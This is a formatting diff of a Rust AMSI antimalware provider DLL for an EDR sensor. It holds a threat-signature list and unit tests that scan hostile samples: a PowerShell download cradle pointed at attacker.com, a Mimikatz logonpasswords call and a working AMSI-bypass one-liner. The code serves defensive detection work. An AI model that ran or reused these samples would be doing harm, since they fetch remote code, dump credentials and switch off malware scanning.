@@ -3,7 +3,9 @@
 use std::ffi::c_void;
 use std::sync::atomic::{AtomicU32, Ordering};
 use windows::core::{GUID, HRESULT, PCWSTR};
-use windows::Win32::Foundation::{BOOL, CLASS_E_CLASSNOTAVAILABLE, E_FAIL, E_NOINTERFACE, E_POINTER, S_FALSE, S_OK};
+use windows::Win32::Foundation::{
+    BOOL, CLASS_E_CLASSNOTAVAILABLE, E_FAIL, E_NOINTERFACE, E_POINTER, S_FALSE, S_OK,
+};
 use windows::Win32::System::Com::CoTaskMemAlloc;
 use windows::Win32::System::Registry::{
     RegCloseKey, RegCreateKeyExW, RegDeleteTreeW, RegSetValueExW, HKEY, HKEY_LOCAL_MACHINE,
@@ -33,7 +35,11 @@ static ACTIVE_INSTANCES: AtomicU32 = AtomicU32::new(0);
 
 #[repr(C)]
 pub struct IUnknownVtbl {
-    pub QueryInterface: unsafe extern "system" fn(this: *mut c_void, riid: *const GUID, ppvObject: *mut *mut c_void) -> HRESULT,
+    pub QueryInterface: unsafe extern "system" fn(
+        this: *mut c_void,
+        riid: *const GUID,
+        ppvObject: *mut *mut c_void,
+    ) -> HRESULT,
     pub AddRef: unsafe extern "system" fn(this: *mut c_void) -> u32,
     pub Release: unsafe extern "system" fn(this: *mut c_void) -> u32,
 }
@@ -41,23 +47,45 @@ pub struct IUnknownVtbl {
 #[repr(C)]
 pub struct IClassFactoryVtbl {
     pub parent: IUnknownVtbl,
-    pub CreateInstance: unsafe extern "system" fn(this: *mut c_void, pUnkOuter: *mut c_void, riid: *const GUID, ppvObject: *mut *mut c_void) -> HRESULT,
+    pub CreateInstance: unsafe extern "system" fn(
+        this: *mut c_void,
+        pUnkOuter: *mut c_void,
+        riid: *const GUID,
+        ppvObject: *mut *mut c_void,
+    ) -> HRESULT,
     pub LockServer: unsafe extern "system" fn(this: *mut c_void, fLock: BOOL) -> HRESULT,
 }
 
 #[repr(C)]
 pub struct IAntimalwareProviderVtbl {
     pub parent: IUnknownVtbl,
-    pub Scan: unsafe extern "system" fn(this: *mut c_void, stream: *mut IAmsiStream, result: *mut u32) -> HRESULT,
+    pub Scan: unsafe extern "system" fn(
+        this: *mut c_void,
+        stream: *mut IAmsiStream,
+        result: *mut u32,
+    ) -> HRESULT,
     pub CloseSession: unsafe extern "system" fn(this: *mut c_void, session: u64),
-    pub DisplayName: unsafe extern "system" fn(this: *mut c_void, displayName: *mut *mut u16) -> HRESULT,
+    pub DisplayName:
+        unsafe extern "system" fn(this: *mut c_void, displayName: *mut *mut u16) -> HRESULT,
 }
 
 #[repr(C)]
 pub struct IAmsiStreamVtbl {
     pub parent: IUnknownVtbl,
-    pub GetAttribute: unsafe extern "system" fn(this: *mut c_void, attribute: u32, dataSize: u32, data: *mut u8, retData: *mut u32) -> HRESULT,
-    pub Read: unsafe extern "system" fn(this: *mut c_void, position: u64, size: u32, buffer: *mut u8, readSize: *mut u32) -> HRESULT,
+    pub GetAttribute: unsafe extern "system" fn(
+        this: *mut c_void,
+        attribute: u32,
+        dataSize: u32,
+        data: *mut u8,
+        retData: *mut u32,
+    ) -> HRESULT,
+    pub Read: unsafe extern "system" fn(
+        this: *mut c_void,
+        position: u64,
+        size: u32,
+        buffer: *mut u8,
+        readSize: *mut u32,
+    ) -> HRESULT,
 }
 
 #[repr(C)]
@@ -102,7 +130,11 @@ static ANTIMALWARE_PROVIDER_VTBL: IAntimalwareProviderVtbl = IAntimalwareProvide
 
 // --- Class Factory Implementation ---
 
-unsafe extern "system" fn cf_query_interface(this: *mut c_void, riid: *const GUID, ppvObject: *mut *mut c_void) -> HRESULT {
+unsafe extern "system" fn cf_query_interface(
+    this: *mut c_void,
+    riid: *const GUID,
+    ppvObject: *mut *mut c_void,
+) -> HRESULT {
     if ppvObject.is_null() {
         return E_POINTER;
     }
@@ -133,7 +165,12 @@ unsafe extern "system" fn cf_release(this: *mut c_void) -> u32 {
     count
 }
 
-unsafe extern "system" fn cf_create_instance(_this: *mut c_void, pUnkOuter: *mut c_void, riid: *const GUID, ppvObject: *mut *mut c_void) -> HRESULT {
+unsafe extern "system" fn cf_create_instance(
+    _this: *mut c_void,
+    pUnkOuter: *mut c_void,
+    riid: *const GUID,
+    ppvObject: *mut *mut c_void,
+) -> HRESULT {
     if ppvObject.is_null() {
         return E_POINTER;
     }
@@ -166,7 +203,11 @@ unsafe extern "system" fn cf_lock_server(_this: *mut c_void, fLock: BOOL) -> HRE
 
 // --- Antimalware Provider Implementation ---
 
-unsafe extern "system" fn prov_query_interface(this: *mut c_void, riid: *const GUID, ppvObject: *mut *mut c_void) -> HRESULT {
+unsafe extern "system" fn prov_query_interface(
+    this: *mut c_void,
+    riid: *const GUID,
+    ppvObject: *mut *mut c_void,
+) -> HRESULT {
     if ppvObject.is_null() {
         return E_POINTER;
     }
@@ -197,7 +238,11 @@ unsafe extern "system" fn prov_release(this: *mut c_void) -> u32 {
     count
 }
 
-unsafe extern "system" fn prov_scan(_this: *mut c_void, stream: *mut IAmsiStream, result: *mut u32) -> HRESULT {
+unsafe extern "system" fn prov_scan(
+    _this: *mut c_void,
+    stream: *mut IAmsiStream,
+    result: *mut u32,
+) -> HRESULT {
     if stream.is_null() || result.is_null() {
         return E_POINTER;
     }
@@ -257,12 +302,24 @@ unsafe extern "system" fn prov_scan(_this: *mut c_void, stream: *mut IAmsiStream
 
     let threat_signatures = [
         ("invoke-mimikatz", "Credential Dumping (Invoke-Mimikatz)"),
-        ("sekurlsa::logonpasswords", "LSASS Memory Extraction (Mimikatz Sekurlsa)"),
+        (
+            "sekurlsa::logonpasswords",
+            "LSASS Memory Extraction (Mimikatz Sekurlsa)",
+        ),
         ("amsiutils", "AMSI Anti-Tamper / Patching Attempt"),
         ("amsiinitfailed", "AMSI Bypass / Memory Patching"),
-        ("[system.reflection.assembly]::load", "Reflective In-Memory Assembly Loading"),
-        ("system.runtime.interopservices.marshal::copy", "Native Memory Injection Primitive"),
-        ("vssadmin delete shadows", "Ransomware Volume Shadow Copy Deletion"),
+        (
+            "[system.reflection.assembly]::load",
+            "Reflective In-Memory Assembly Loading",
+        ),
+        (
+            "system.runtime.interopservices.marshal::copy",
+            "Native Memory Injection Primitive",
+        ),
+        (
+            "vssadmin delete shadows",
+            "Ransomware Volume Shadow Copy Deletion",
+        ),
         ("wmic shadowcopy delete", "Ransomware Shadow Copy Deletion"),
         ("virtualalloc", "Memory Shellcode Allocation Primitive"),
         ("createremotethread", "Cross-Process Thread Injection"),
@@ -302,7 +359,10 @@ unsafe extern "system" fn prov_scan(_this: *mut c_void, stream: *mut IAmsiStream
 
 unsafe extern "system" fn prov_close_session(_this: *mut c_void, _session: u64) {}
 
-unsafe extern "system" fn prov_display_name(_this: *mut c_void, displayName: *mut *mut u16) -> HRESULT {
+unsafe extern "system" fn prov_display_name(
+    _this: *mut c_void,
+    displayName: *mut *mut u16,
+) -> HRESULT {
     if displayName.is_null() {
         return E_POINTER;
     }
@@ -325,8 +385,8 @@ unsafe extern "system" fn prov_display_name(_this: *mut c_void, displayName: *mu
 
 fn notify_service_ipc(event_type: &str, reason: &str, content_len: usize) {
     use std::fs::OpenOptions;
-    use std::os::windows::fs::OpenOptionsExt;
     use std::io::Write;
+    use std::os::windows::fs::OpenOptionsExt;
 
     let pid = std::process::id();
     let exe_name = std::env::current_exe()
@@ -350,7 +410,12 @@ fn notify_service_ipc(event_type: &str, reason: &str, content_len: usize) {
 
     // Fast check: only attempt write if pipe is available, preventing host process delay
     unsafe {
-        if windows::Win32::System::Pipes::WaitNamedPipeW(windows::core::w!(r"\\.\pipe\InsiEDR-Telemetry-IPC"), 5).as_bool() {
+        if windows::Win32::System::Pipes::WaitNamedPipeW(
+            windows::core::w!(r"\\.\pipe\InsiEDR-Telemetry-IPC"),
+            5,
+        )
+        .as_bool()
+        {
             // Write access without the right to create pipe instances, which users do not have.
             if let Ok(mut pipe) = OpenOptions::new()
                 .write(true)
@@ -365,7 +430,8 @@ fn notify_service_ipc(event_type: &str, reason: &str, content_len: usize) {
 
 // --- DLL Lifetime & COM Registration ---
 
-static mut DLL_HMODULE: windows::Win32::Foundation::HMODULE = windows::Win32::Foundation::HMODULE(std::ptr::null_mut());
+static mut DLL_HMODULE: windows::Win32::Foundation::HMODULE =
+    windows::Win32::Foundation::HMODULE(std::ptr::null_mut());
 
 /// COM DLL entry point called by Windows when `insiedr_amsi.dll` is loaded or unloaded.
 ///
@@ -377,7 +443,8 @@ pub unsafe extern "system" fn DllMain(
     reason: u32,
     _reserved: *mut c_void,
 ) -> BOOL {
-    if reason == 1 { // DLL_PROCESS_ATTACH
+    if reason == 1 {
+        // DLL_PROCESS_ATTACH
         DLL_HMODULE = hinst;
     }
     BOOL(1)
@@ -435,20 +502,24 @@ pub unsafe extern "system" fn DllCanUnloadNow() -> HRESULT {
 pub unsafe extern "system" fn DllRegisterServer() -> HRESULT {
     let clsid_str = "{4D8B41D8-927A-45C6-A6F7-4A47E53B0B2E}\0";
     let mut module_path = [0u16; 512];
-    
+
     // Pass captured DLL_HMODULE to obtain the path of insiedr_amsi.dll rather than the host .exe
-    let len = windows::Win32::System::LibraryLoader::GetModuleFileNameW(
-        DLL_HMODULE,
-        &mut module_path,
-    );
+    let len =
+        windows::Win32::System::LibraryLoader::GetModuleFileNameW(DLL_HMODULE, &mut module_path);
     if len == 0 {
         return E_FAIL;
     }
 
     // 1. Register CLSID in InprocServer32
-    let clsid_key = format!("SOFTWARE\\Classes\\CLSID\\{}\0", clsid_str.trim_matches('\0'));
-    let inproc_key = format!("SOFTWARE\\Classes\\CLSID\\{}\\InprocServer32\0", clsid_str.trim_matches('\0'));
-    
+    let clsid_key = format!(
+        "SOFTWARE\\Classes\\CLSID\\{}\0",
+        clsid_str.trim_matches('\0')
+    );
+    let inproc_key = format!(
+        "SOFTWARE\\Classes\\CLSID\\{}\\InprocServer32\0",
+        clsid_str.trim_matches('\0')
+    );
+
     let mut hkey = HKEY::default();
     let clsid_w: Vec<u16> = clsid_key.encode_utf16().collect();
     if RegCreateKeyExW(
@@ -461,7 +532,9 @@ pub unsafe extern "system" fn DllRegisterServer() -> HRESULT {
         None,
         &mut hkey,
         None,
-    ).is_err() {
+    )
+    .is_err()
+    {
         return E_FAIL;
     }
 
@@ -472,7 +545,10 @@ pub unsafe extern "system" fn DllRegisterServer() -> HRESULT {
         PCWSTR::null(),
         0,
         REG_SZ,
-        Some(std::slice::from_raw_parts(desc_w.as_ptr() as *const u8, desc_w.len() * 2)),
+        Some(std::slice::from_raw_parts(
+            desc_w.as_ptr() as *const u8,
+            desc_w.len() * 2,
+        )),
     );
     let _ = RegCloseKey(hkey);
 
@@ -487,13 +563,18 @@ pub unsafe extern "system" fn DllRegisterServer() -> HRESULT {
         None,
         &mut hkey,
         None,
-    ).is_ok() {
+    )
+    .is_ok()
+    {
         let _ = RegSetValueExW(
             hkey,
             PCWSTR::null(),
             0,
             REG_SZ,
-            Some(std::slice::from_raw_parts(module_path.as_ptr() as *const u8, len as usize * 2)),
+            Some(std::slice::from_raw_parts(
+                module_path.as_ptr() as *const u8,
+                len as usize * 2,
+            )),
         );
         let threading = "Both\0";
         let thread_w: Vec<u16> = threading.encode_utf16().collect();
@@ -504,13 +585,19 @@ pub unsafe extern "system" fn DllRegisterServer() -> HRESULT {
             PCWSTR(name_th_w.as_ptr()),
             0,
             REG_SZ,
-            Some(std::slice::from_raw_parts(thread_w.as_ptr() as *const u8, thread_w.len() * 2)),
+            Some(std::slice::from_raw_parts(
+                thread_w.as_ptr() as *const u8,
+                thread_w.len() * 2,
+            )),
         );
         let _ = RegCloseKey(hkey);
     }
 
     // 2. Register under AMSI Providers
-    let amsi_prov_key = format!("SOFTWARE\\Microsoft\\AMSI\\Providers\\{}\0", clsid_str.trim_matches('\0'));
+    let amsi_prov_key = format!(
+        "SOFTWARE\\Microsoft\\AMSI\\Providers\\{}\0",
+        clsid_str.trim_matches('\0')
+    );
     let amsi_w: Vec<u16> = amsi_prov_key.encode_utf16().collect();
     if RegCreateKeyExW(
         HKEY_LOCAL_MACHINE,
@@ -522,13 +609,18 @@ pub unsafe extern "system" fn DllRegisterServer() -> HRESULT {
         None,
         &mut hkey,
         None,
-    ).is_ok() {
+    )
+    .is_ok()
+    {
         let _ = RegSetValueExW(
             hkey,
             PCWSTR::null(),
             0,
             REG_SZ,
-            Some(std::slice::from_raw_parts(desc_w.as_ptr() as *const u8, desc_w.len() * 2)),
+            Some(std::slice::from_raw_parts(
+                desc_w.as_ptr() as *const u8,
+                desc_w.len() * 2,
+            )),
         );
         let _ = RegCloseKey(hkey);
     }
@@ -543,11 +635,17 @@ pub unsafe extern "system" fn DllRegisterServer() -> HRESULT {
 #[no_mangle]
 pub unsafe extern "system" fn DllUnregisterServer() -> HRESULT {
     let clsid_str = "{4D8B41D8-927A-45C6-A6F7-4A47E53B0B2E}\0";
-    let clsid_key = format!("SOFTWARE\\Classes\\CLSID\\{}\0", clsid_str.trim_matches('\0'));
+    let clsid_key = format!(
+        "SOFTWARE\\Classes\\CLSID\\{}\0",
+        clsid_str.trim_matches('\0')
+    );
     let clsid_w: Vec<u16> = clsid_key.encode_utf16().collect();
     let _ = RegDeleteTreeW(HKEY_LOCAL_MACHINE, PCWSTR(clsid_w.as_ptr()));
 
-    let amsi_prov_key = format!("SOFTWARE\\Microsoft\\AMSI\\Providers\\{}\0", clsid_str.trim_matches('\0'));
+    let amsi_prov_key = format!(
+        "SOFTWARE\\Microsoft\\AMSI\\Providers\\{}\0",
+        clsid_str.trim_matches('\0')
+    );
     let amsi_w: Vec<u16> = amsi_prov_key.encode_utf16().collect();
     let _ = RegDeleteTreeW(HKEY_LOCAL_MACHINE, PCWSTR(amsi_w.as_ptr()));
 
@@ -574,7 +672,11 @@ mod tests {
         Read: mock_read,
     };
 
-    unsafe extern "system" fn mock_qi(_: *mut c_void, _: *const GUID, _: *mut *mut c_void) -> HRESULT {
+    unsafe extern "system" fn mock_qi(
+        _: *mut c_void,
+        _: *const GUID,
+        _: *mut *mut c_void,
+    ) -> HRESULT {
         S_OK
     }
     unsafe extern "system" fn mock_addref(_: *mut c_void) -> u32 {
@@ -583,7 +685,13 @@ mod tests {
     unsafe extern "system" fn mock_release(_: *mut c_void) -> u32 {
         1
     }
-    unsafe extern "system" fn mock_get_attr(this: *mut c_void, attr: u32, _: u32, data: *mut u8, ret: *mut u32) -> HRESULT {
+    unsafe extern "system" fn mock_get_attr(
+        this: *mut c_void,
+        attr: u32,
+        _: u32,
+        data: *mut u8,
+        ret: *mut u32,
+    ) -> HRESULT {
         let stream = &*(this as *const MockStreamWrapper);
         if attr == AMSI_ATTRIBUTE_CONTENT_SIZE {
             let size = stream.content.len() as u64;
@@ -592,7 +700,13 @@ mod tests {
         }
         S_OK
     }
-    unsafe extern "system" fn mock_read(this: *mut c_void, pos: u64, size: u32, buf: *mut u8, read: *mut u32) -> HRESULT {
+    unsafe extern "system" fn mock_read(
+        this: *mut c_void,
+        pos: u64,
+        size: u32,
+        buf: *mut u8,
+        read: *mut u32,
+    ) -> HRESULT {
         let stream = &*(this as *const MockStreamWrapper);
         let start = pos as usize;
         let end = (pos as usize + size as usize).min(stream.content.len());
@@ -616,7 +730,12 @@ mod tests {
             // 2. Verify IClassFactory creates IAntimalwareProvider
             let cf = ppv as *mut InsiAmsiClassFactory;
             let mut prov_ppv = std::ptr::null_mut();
-            let hr2 = ((*(*cf).lpVtbl).CreateInstance)(ppv, std::ptr::null_mut(), &IID_IANTIMALWARE_PROVIDER, &mut prov_ppv);
+            let hr2 = ((*(*cf).lpVtbl).CreateInstance)(
+                ppv,
+                std::ptr::null_mut(),
+                &IID_IANTIMALWARE_PROVIDER,
+                &mut prov_ppv,
+            );
             assert_eq!(hr2, S_OK);
             assert!(!prov_ppv.is_null());
 
@@ -626,7 +745,11 @@ mod tests {
                 content: b"Write-Host 'InsiEDR Enterprise Sensor Initialized'".to_vec(),
             };
             let mut result = 999;
-            let scan_hr = prov_scan(prov_ppv, &mock_clean as *const MockStreamWrapper as *mut IAmsiStream, &mut result);
+            let scan_hr = prov_scan(
+                prov_ppv,
+                &mock_clean as *const MockStreamWrapper as *mut IAmsiStream,
+                &mut result,
+            );
             assert_eq!(scan_hr, S_OK);
             assert_eq!(result, AMSI_RESULT_CLEAN);
 
@@ -636,7 +759,11 @@ mod tests {
                 content: b"IEX (New-Object Net.WebClient).DownloadString('http://attacker.com/beacon.ps1')".to_vec(),
             };
             let mut result1 = 999;
-            let threat_hr1 = prov_scan(prov_ppv, &mock_threat1 as *const MockStreamWrapper as *mut IAmsiStream, &mut result1);
+            let threat_hr1 = prov_scan(
+                prov_ppv,
+                &mock_threat1 as *const MockStreamWrapper as *mut IAmsiStream,
+                &mut result1,
+            );
             assert_eq!(threat_hr1, S_OK);
             assert_eq!(result1, AMSI_RESULT_DETECTED);
 
@@ -646,7 +773,11 @@ mod tests {
                 content: b"function Invoke-Mimikatz { sekurlsa::logonpasswords }".to_vec(),
             };
             let mut result2 = 999;
-            let threat_hr2 = prov_scan(prov_ppv, &mock_threat2 as *const MockStreamWrapper as *mut IAmsiStream, &mut result2);
+            let threat_hr2 = prov_scan(
+                prov_ppv,
+                &mock_threat2 as *const MockStreamWrapper as *mut IAmsiStream,
+                &mut result2,
+            );
             assert_eq!(threat_hr2, S_OK);
             assert_eq!(result2, AMSI_RESULT_DETECTED);
 
@@ -656,7 +787,11 @@ mod tests {
                 content: b"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)".to_vec(),
             };
             let mut result3 = 999;
-            let threat_hr3 = prov_scan(prov_ppv, &mock_threat3 as *const MockStreamWrapper as *mut IAmsiStream, &mut result3);
+            let threat_hr3 = prov_scan(
+                prov_ppv,
+                &mock_threat3 as *const MockStreamWrapper as *mut IAmsiStream,
+                &mut result3,
+            );
             assert_eq!(threat_hr3, S_OK);
             assert_eq!(result3, AMSI_RESULT_DETECTED);
 
@@ -667,7 +802,11 @@ mod tests {
                 content: utf16_mimikatz.as_bytes().to_vec(),
             };
             let mut result4 = 999;
-            let threat_hr4 = prov_scan(prov_ppv, &mock_threat4 as *const MockStreamWrapper as *mut IAmsiStream, &mut result4);
+            let threat_hr4 = prov_scan(
+                prov_ppv,
+                &mock_threat4 as *const MockStreamWrapper as *mut IAmsiStream,
+                &mut result4,
+            );
             assert_eq!(threat_hr4, S_OK);
             assert_eq!(result4, AMSI_RESULT_DETECTED);
 
@@ -678,5 +817,3 @@ mod tests {
         }
     }
 }
-
-
